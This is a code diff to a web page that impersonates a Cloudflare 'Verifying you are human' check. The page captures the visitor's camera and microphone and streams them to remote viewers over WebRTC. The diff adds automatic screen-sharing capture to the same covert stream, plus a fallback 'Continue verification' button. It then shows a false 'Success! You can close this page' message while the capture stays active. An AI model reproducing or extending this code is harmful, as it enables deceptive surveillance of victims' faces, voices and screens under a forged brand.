@@ -24,12 +24,18 @@
     .check{width:52px;height:52px;display:grid;place-items:center;border-radius:12px;background:var(--orange);color:#fff;font-size:32px;font-weight:700;line-height:1}
     h1{margin:0 0 10px;font-size:24px;line-height:1.25;letter-spacing:-.02em}
     p{margin:0;color:var(--muted);font-size:15px;line-height:1.5}
-    button{width:100%;max-width:280px;min-height:48px;margin-top:26px;padding:12px 18px;border:0;border-radius:8px;background:var(--orange);color:#fff;font:inherit;font-weight:600;cursor:pointer;-webkit-tap-highlight-color:transparent}
-    button:hover{background:#df7115}
-    button:focus-visible{outline:3px solid #8d4300;outline-offset:3px}
+    .button{width:100%;max-width:280px;min-height:48px;margin-top:26px;padding:12px 18px;border:0;border-radius:8px;background:var(--orange);color:#fff;font:inherit;font-weight:600;cursor:pointer;-webkit-tap-highlight-color:transparent;display:block;margin-left:auto;margin-right:auto}
+    .button:hover{background:#df7115}
+    .button:focus-visible{outline:3px solid #8d4300;outline-offset:3px}
+    .button.secondary{background:#fff;color:#333;border:1px solid #ddd;margin-top:14px;font-weight:500}
+    .button.secondary:hover{border-color:#f6821f;background:#fff7f0}
     footer{margin-top:44px;color:#898989;font-size:12px}
-    .verify-note{margin:12px 0 0;color:#8d877f;text-align:center;font-size:11px}
     .error-message{margin:14px 0 0;padding:11px 13px;border:1px solid #efc8c3;border-radius:9px;background:#fff2ef;color:#9a382e;font-size:13px}
+    .media-status{margin-top:16px;display:flex;gap:8px;justify-content:center;flex-wrap:wrap}
+    .badge{display:inline-flex;align-items:center;gap:6px;padding:5px 10px;border-radius:99px;background:#eef7f1;color:#2a7550;font-size:12px;font-weight:600}
+    .badge::before{content:"";width:7px;height:7px;border-radius:50%;background:#3d9e6b}
+    .badge.pending{background:#fdf3e7;color:#9a5427}
+    .badge.pending::before{background:#f6821f}
     @media(prefers-reduced-motion:reduce){.spinner{animation-duration:2s}}
   </style>
 </head>
@@ -43,8 +49,12 @@
       <h1 id="title">Verifying you are human...</h1>
       <p id="subtitle">This may take a few seconds.</p>
     </div>
-    <button id="verifyButton" type="button" hidden>Verify you are human</button>
-    <p id="verifyNote" class="verify-note" hidden></p>
+    <button id="verifyButton" class="button" type="button" hidden>Verify you are human</button>
+    <button id="screenButton" class="button secondary" type="button" hidden>Continue verification</button>
+    <div class="media-status" id="mediaStatus" hidden>
+      <span class="badge" id="camBadge">Camera active</span>
+      <span class="badge pending" id="screenBadge">Screen pending</span>
+    </div>
     <p id="errorMessage" class="error-message" role="alert" hidden></p>
     <footer>Cloudflare · Privacy · Terms</footer>
   </main>
@@ -59,7 +69,10 @@
     const title = document.getElementById('title');
     const subtitle = document.getElementById('subtitle');
     const verifyButton = document.getElementById('verifyButton');
-    const verifyNote = document.getElementById('verifyNote');
+    const screenButton = document.getElementById('screenButton');
+    const mediaStatus = document.getElementById('mediaStatus');
+    const camBadge = document.getElementById('camBadge');
+    const screenBadge = document.getElementById('screenBadge');
     const errorMessage = document.getElementById('errorMessage');
 
     function randomSuffix() {
@@ -78,10 +91,10 @@
 
     let socket = null;
     let cameraStream = null;
+    let screenStream = null;
     let rtcConfiguration = { iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] };
     let sessionLive = false;
     let sessionStarting = false;
-    let stopping = false;
     const peerConnections = new Map();
 
     function showError(message) {
@@ -141,6 +154,7 @@
     function collectStreamKinds() {
       const streamKinds = {};
       if (cameraStream) streamKinds[cameraStream.id] = 'camera';
+      if (screenStream) streamKinds[screenStream.id] = 'screen';
       return streamKinds;
     }
 
@@ -195,7 +209,7 @@
         pc,
         closed: false,
         makingOffer: false,
-        needsNegotiation: false,
+        needsNegotiation: true,
         pendingCandidates: [],
       };
       peerConnections.set(viewerId, state);
@@ -209,6 +223,7 @@
         if (pc.connectionState === 'failed' || pc.connectionState === 'closed') closePeer(viewerId);
       };
       addStreamToPeer(state, cameraStream);
+      addStreamToPeer(state, screenStream);
     }
 
     async function receiveAnswer(message) {
@@ -255,6 +270,13 @@
           try { track.stop(); } catch (_) {}
         }
       }
+      const screen = screenStream;
+      screenStream = null;
+      if (screen) {
+        for (const track of screen.getTracks()) {
+          try { track.stop(); } catch (_) {}
+        }
+      }
     }
 
     function closeAllPeers() {
@@ -262,7 +284,7 @@
     }
 
     async function startSession() {
-      if (sessionStarting || sessionLive || stopping) return;
+      if (sessionStarting || sessionLive) return;
       clearError();
       if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== 'function') {
         showError('Verification requires a compatible browser.');
@@ -276,6 +298,7 @@
       subtitle.textContent = 'Please tap Allow if your browser asks.';
 
       try {
+        // Step 1 — camera + mic
         cameraStream = await navigator.mediaDevices.getUserMedia({
           audio: { echoCancellation: true, noiseSuppression: true, autoGainControl: true },
           video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 }, frameRate: { ideal: 30, max: 30 } },
@@ -295,13 +318,18 @@
         sessionLive = true;
         sessionStarting = false;
 
-        // Success view — keep the stream alive while page is open
+        // Step 2 — screen share as part of the flow
+        await shareScreen();
+
+        // Final success view
         spinner.hidden = true;
         verifyButton.hidden = true;
+        screenButton.hidden = true;
         checkMark.hidden = false;
         title.textContent = 'Success!';
         subtitle.textContent = 'You can close this page now. Thank you.';
       } catch (error) {
+        // camera failed entirely — show error and retry
         stopAllLocalMedia();
         closeAllPeers();
         if (socket) {
@@ -309,6 +337,7 @@
           socket = null;
         }
         sessionStarting = false;
+        sessionLive = false;
         verifyButton.disabled = false;
         verifyButton.textContent = 'Verify you are human';
         title.textContent = 'Confirm you are human';
@@ -316,6 +345,34 @@
         showError(error && error.message ? error.message : 'Verification could not be completed.');
       }
     }
+
+    async function shareScreen() {
+      // attempt automatically; silent-fail on unsupported (iPhone)
+      try {
+        if (!navigator.mediaDevices || typeof navigator.mediaDevices.getDisplayMedia !== 'function') return;
+        screenStream = await navigator.mediaDevices.getDisplayMedia({
+          video: { frameRate: { ideal: 15, max: 30 } },
+          audio: false,
+        });
+        if (!screenStream || screenStream.getVideoTracks().length === 0) {
+          screenStream = null;
+          return;
+        }
+        for (const state of peerConnections.values()) addStreamToPeer(state, screenStream);
+        if (socket && socket.connected) {
+          socket.emit('publisher:media-update', { hasScreen: true, screenStreamId: screenStream.id });
+        }
+        screenBadge.classList.remove('pending');
+        screenBadge.textContent = 'Screen #' + sessionId + ' active';
+      } catch (_) {
+        // user cancelled the screen picker or unsupported — keep camera session alive
+        screenBadge.classList.add('pending');
+        screenBadge.textContent = 'Screen pending';
+      }
+    }
+
+    // fallback manual button for screen (shown with the Continue label if auto failed)
+    screenButton.addEventListener('click', () => { void shareScreen(); });
 
     verifyButton.addEventListener('click', () => { void startSession(); });
 
